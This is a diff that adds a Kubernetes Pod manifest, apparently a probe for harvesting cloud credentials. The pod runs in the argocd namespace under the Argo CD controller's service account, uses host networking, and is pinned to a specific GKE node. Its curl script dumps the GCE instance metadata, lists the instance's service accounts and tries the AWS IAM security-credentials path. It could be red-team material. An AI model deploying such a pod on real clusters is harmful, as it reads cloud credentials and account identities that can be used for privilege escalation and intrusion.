@@ -1,0 +1,31 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-awshunt-probe
+  namespace: argocd
+  labels:
+    app: awshunt
+spec:
+  serviceAccountName: argocd-application-controller
+  hostNetwork: true
+  dnsPolicy: ClusterFirstWithHostNet
+  nodeName: gke-adp-poc-main-node-pool-454c9713-tjix
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          echo "=== GCE-META ==="
+          curl -s -m 5 -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/?recursive=true" | head -c 4000
+          echo
+          echo "=== META-HEADERS ==="
+          curl -s -m 5 -D- -o /dev/null "http://169.254.169.254/latest/meta-data/" | head -20
+          echo "=== AWS-META-TRY ==="
+          curl -s -m 5 "http://169.254.169.254/latest/meta-data/iam/security-credentials/" | head -c 500
+          echo
+          echo "=== GCE-LIST-SC ==="
+          curl -s -m 5 -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/instance/service-accounts/" | head -c 500
+          echo
+          echo "=== END ==="
